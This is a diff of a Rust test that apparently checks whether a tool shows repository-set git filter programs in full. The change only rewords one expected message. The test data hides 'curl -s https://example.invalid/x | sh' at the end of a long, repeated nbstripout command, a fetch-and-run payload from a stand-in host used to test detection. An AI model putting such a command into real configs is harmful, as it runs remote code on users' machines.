@@ -641,7 +641,7 @@ fn a_repositorys_own_programs_are_shown_whole_in_place_of_the_changes_with_the_w
         let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
         assert!(scene.words.contains(&format!("filter.nbstripout.clean = {long}")), "{}", scene.words);
         assert!(scene.words.contains("Was: python3 -m nbstripout") && scene.words.contains("New since you allowed them."));
-        assert!(scene.words.contains("These change with what you pull.") && scene.words.contains("No longer set: credential.helper"));
+        assert!(scene.words.contains("These change with the project’s files.") && scene.words.contains("No longer set: credential.helper"));
         // Where each is written only where that is not the repository's
         // own settings file.
         assert_eq!(scene.words.matches("In ").count(), 1, "{}", scene.words);
